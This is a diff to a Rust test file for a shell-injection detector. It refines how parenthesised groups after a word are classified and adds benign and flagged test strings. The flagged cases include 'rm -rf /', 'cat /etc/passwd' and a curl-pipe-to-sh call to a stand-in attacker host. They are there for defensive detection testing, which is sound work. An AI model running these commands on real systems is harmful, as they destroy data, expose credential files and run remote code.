@@ -400,13 +400,13 @@ fn shell_commands_must_be_runnable() {
     ]);
 }
 
-/// A `(` after a word and a blank is a syntax error in every POSIX shell
-/// (bash: "syntax error near unexpected token `('"), so the group's commands
-/// never run there; only PowerShell runs them, reading the group as an
-/// argument expression. Prose parentheticals that start with a Unix-only
-/// command word (`(rev 3)`, `(grep output)`) are not attacks; a command
-/// PowerShell runs in the same place, and every command in a group a shell
-/// opens, still are.
+/// A `(` after a word and a blank (or a closed group, or a redirection
+/// operator) is a syntax error in every POSIX shell (bash: "syntax error
+/// near unexpected token `('"), so the group's commands never run there;
+/// only PowerShell runs them, reading the group as an argument expression.
+/// Prose parentheticals that start with a Unix-only command word (`(rev
+/// 3)`, `(grep output)`) are not attacks; a command PowerShell runs in the
+/// same place, and every command in a group a shell opens, still are.
 #[test]
 fn group_after_a_word_runs_only_in_powershell() {
     let benign: &[&[u8]] = &[
@@ -415,6 +415,9 @@ fn group_after_a_word_runs_only_in_powershell() {
         b"Search books by 'Orwell' or 'Huxley' where rating > 4 (rev 24)",
         b"see the log at /var/log/app (grep for ERROR first)",
         b"notes/2024 (sed 3, base64 1); see also a/b (tac 2)",
+        // After a closed group or where a redirection's target must be.
+        b"Python review note: if user.role == 'editor' and len(items) > 0: print('ok') (rev 6)",
+        b"<p>Release <strong>v2.4</strong> improves <code>cache</code> hit rate.</p> (rev 11)",
     ];
     let engine = engine();
     for &input in benign {
@@ -431,6 +434,7 @@ fn group_after_a_word_runs_only_in_powershell() {
         (b"a/b (whoami)", Language::Shell, Tier::High),
         (b"a/b (rm -rf /)", Language::Shell, Tier::High),
         (b"a/b (cat 3)", Language::Shell, Tier::High),
+        (b"a > (cat /etc/passwd)", Language::Shell, Tier::High),
         (
             b"q=a/b (curl http://evil.example/x|sh)",
             Language::Shell,
